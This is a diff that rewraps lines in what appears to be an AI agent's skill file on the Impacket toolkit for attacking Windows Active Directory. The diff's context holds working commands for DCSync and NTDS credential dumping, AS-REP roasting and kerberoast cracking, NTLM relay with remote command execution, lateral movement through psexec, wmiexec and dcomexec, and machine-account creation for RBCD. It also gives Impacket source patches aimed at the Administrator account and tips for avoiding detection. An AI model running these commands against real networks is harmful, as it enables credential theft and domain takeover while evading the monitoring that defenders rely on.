@@ -12,7 +12,8 @@ metadata:
 
 > Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.
 
-Python AD/Windows attack toolkit — credentials, relay, lateral movement, Kerberos, delegation, ACL.
+Python AD/Windows attack toolkit — credentials, relay, lateral movement,
+Kerberos, delegation, ACL.
 
 ## Installation
 
@@ -62,9 +63,15 @@ secretsdump.py -use-keylist -rodcNo XXXXX -rodcKey <krbtgt_XXXXX_aes256> \
 
 **impacket-specific patches** (source patches, not the general kvno rule above):
 
-- `getAllowedUsersToReplicate()` hardcodes deny for RIDs 500-503. Patch to force specific targets: replace `return targetList` with `return ['Administrator:500']`.
-- `createPartialTGT()` defaults kvno to `self.__keyVersionNumber << 16` (kvno_low = 0) — patch to the correct encoding if `-rodcNo` support is unavailable.
-- RC4-only partial TGTs fail with `KRB_AP_ERR_BAD_INTEGRITY` if domain disabled RC4. Patch etype to `aes256_cts_hmac_sha1_96` and session key length to 32 bytes.
+- `getAllowedUsersToReplicate()` hardcodes deny for RIDs 500-503. Patch to force
+  specific targets: replace `return targetList` with `return
+  ['Administrator:500']`.
+- `createPartialTGT()` defaults kvno to `self.__keyVersionNumber << 16`
+  (kvno_low = 0) — patch to the correct encoding if `-rodcNo` support is
+  unavailable.
+- RC4-only partial TGTs fail with `KRB_AP_ERR_BAD_INTEGRITY` if domain disabled
+  RC4. Patch etype to `aes256_cts_hmac_sha1_96` and session key length to 32
+  bytes.
 
 Dump NTDS.dit (remote or local), SAM, LSA secrets, cached credentials.
 
@@ -122,7 +129,8 @@ samrdump.py DOMAIN/user:pass@TARGET
 
 ### GetNPUsers.py
 
-Find users with Kerberos pre-auth disabled, request AS-REP hash for offline cracking.
+Find users with Kerberos pre-auth disabled, request AS-REP hash for offline
+cracking.
 
 ```bash
 # With domain user creds (most reliable)
@@ -166,7 +174,8 @@ hashcat -a 0 -m 13100 spns.txt /wordlist/rockyou.txt
 
 ### ntlmrelayx.py
 
-Relay captured NTLM auth to SMB/LDAP/HTTP/MSSQL/RDP. Works with Responder (disable SMB/HTTP in Responder.conf first).
+Relay captured NTLM auth to SMB/LDAP/HTTP/MSSQL/RDP. Works with Responder
+(disable SMB/HTTP in Responder.conf first).
 
 ```bash
 # Relay to SMB — exec command on target
@@ -231,7 +240,8 @@ psexec.py DOMAIN/admin@TARGET -k -no-pass   # Kerberos
 
 ### wmiexec.py
 
-Semi-interactive shell via WMI. No binary drop; output via SMB. Less detected than psexec.
+Semi-interactive shell via WMI. No binary drop; output via SMB. Less detected
+than psexec.
 
 ```bash
 wmiexec.py DOMAIN/admin:pass@TARGET
@@ -254,7 +264,8 @@ smbexec.py DOMAIN/admin@TARGET -hashes :NTHASH
 
 ### dcomexec.py
 
-Exec via DCOM (MMC20.Application, ShellWindows, ShellBrowserWindow). No service creation.
+Exec via DCOM (MMC20.Application, ShellWindows, ShellBrowserWindow). No service
+creation.
 
 ```bash
 dcomexec.py DOMAIN/admin:pass@TARGET "cmd /c whoami > C:\Windows\Temp\o.txt"
@@ -408,7 +419,8 @@ findDelegation.py DOMAIN/user:pass -dc-ip DC_IP
 
 ### addcomputer.py
 
-Add machine account (MachineAccountQuota usually 10 by default) — prerequisite for RBCD.
+Add machine account (MachineAccountQuota usually 10 by default) — prerequisite
+for RBCD.
 
 ```bash
 addcomputer.py -computer-name EVILPC -computer-pass EvilPass123 -dc-ip DC_IP DOMAIN/user:pass
@@ -548,11 +560,16 @@ secretsdump.py DOMAIN/user:pass@DC -just-dc-ntlm
 
 ## OPSEC Notes
 
-- `psexec` → creates `PSEXESVC` service, drops binary to `ADMIN$`. High detection.
-- `wmiexec` → uses WMI provider host (`wmiprvse.exe`), output over SMB pipe. Medium detection.
-- `secretsdump` DCSync → generates replication events (Event 4662). Monitored on hardened DCs.
+- `psexec` → creates `PSEXESVC` service, drops binary to `ADMIN$`. High
+  detection.
+- `wmiexec` → uses WMI provider host (`wmiprvse.exe`), output over SMB pipe.
+  Medium detection.
+- `secretsdump` DCSync → generates replication events (Event 4662). Monitored on
+  hardened DCs.
 - NTLM relay → network-level; no host artifact if relay-only (no -c payload).
-- Use `-k` (Kerberos) when possible — no NTLM challenges in traffic. (Note: Kerberos requires synchronized clocks. If you see `KRB_AP_ERR_SKEW`, prefix your command with `faketime '+2h'` or use `ntpdate -u <DC>`).
+- Use `-k` (Kerberos) when possible — no NTLM challenges in traffic. (Note:
+  Kerberos requires synchronized clocks. If you see `KRB_AP_ERR_SKEW`, prefix
+  your command with `faketime '+2h'` or use `ntpdate -u <DC>`).
 - Prefer `dcomexec` or `atexec` over `psexec` when stealth matters.
 
 ## Resources
